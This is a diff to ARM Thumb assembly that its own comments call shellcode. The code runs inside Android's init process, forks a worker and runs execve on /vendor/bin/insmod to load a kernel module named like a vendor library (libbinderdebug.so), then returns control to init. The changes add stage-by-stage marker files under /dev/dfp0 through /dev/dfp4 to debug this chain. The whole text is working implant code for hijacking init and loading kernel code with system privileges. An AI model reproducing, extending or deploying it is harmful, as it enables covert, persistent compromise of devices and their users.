@@ -208,6 +208,21 @@ thumb_exe_path:
 thumb_ko_target:
     .ascii "/vendor/lib/libbinderdebug.so\0"
     .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
+.balign 4
+thumb_dfp0:
+    .asciz "/dev/dfp0"
+.balign 4
+thumb_dfp1:
+    .asciz "/dev/dfp1"
+.balign 4
+thumb_dfp2:
+    .asciz "/dev/dfp2"
+.balign 4
+thumb_dfp3:
+    .asciz "/dev/dfp3"
+.balign 4
+thumb_dfp4:
+    .asciz "/dev/dfp4"
     .balign 4
     .global libcxx_thumb_ko_target_off
 libcxx_thumb_ko_target_off:
@@ -231,6 +246,18 @@ libcxx_thumb_start:
     cmp     r0, #1
     bne     thumb_return
 
+    // dfp0: init entered the shellcode
+    push    {r0-r3, r7}
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_dfp0
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    mov     r7, #SYS_close
+    svc     0
+    pop     {r0-r3, r7}
+
     // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
     movw32  r0, 0xFFFFFF9C              // AT_FDCWD
     adr     r1, thumb_mutex_file
@@ -239,7 +266,19 @@ libcxx_thumb_start:
     movw32  r7, SYS_openat
     svc     0
     cmn     r0, #1
-    bcc     thumb_return
+    bcc     thumb_eexist                // already present: replay-and-return
+
+    // dfp1: mutex created (first init entry)
+    push    {r0-r3, r7}
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_dfp1
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    mov     r7, #SYS_close
+    svc     0
+    pop     {r0-r3, r7}
 
     sub     sp, sp, #16
 
@@ -260,8 +299,22 @@ libcxx_thumb_start:
     add     sp, sp, #16
 
     cmp     r0, #0
-    bne     thumb_return                // parent returns to init
+    beq     thumb_child                 // child continues; parent marks and returns
 
+    // dfp2: clone parent returning to init
+    push    {r0-r3, r7}
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_dfp2
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    mov     r7, #SYS_close
+    svc     0
+    pop     {r0-r3, r7}
+    b       thumb_eexist
+
+thumb_child:
     // ── worker child ──────────────────────────────────────────────────────
     sub     sp, sp, #32
 
@@ -287,6 +340,18 @@ libcxx_thumb_start:
     mov     r7, #SYS_write
     svc     0
 
+    // dfp3: grandchild about to execve insmod
+    push    {r0-r3, r7}
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_dfp3
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    mov     r7, #SYS_close
+    svc     0
+    pop     {r0-r3, r7}
+
     // execve("/vendor/bin/insmod", [exe_path, ko_target, NULL], NULL)
     adr     r1, thumb_exe_path
     str     r1, [sp]
@@ -304,6 +369,20 @@ thumb_myexit:
     mov     r0, #1
     mov     r7, #SYS_exit
     svc     0
+
+thumb_eexist:
+    // dfp4: reaching here means the shellcode is running and is about to
+    // replay the hook window + jmpback (first init re-entry, or mutex seen)
+    push    {r0-r3, r7}
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_dfp4
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    mov     r7, #SYS_close
+    svc     0
+    pop     {r0-r3, r7}
 
 thumb_return:
     pop     {r4-r7}
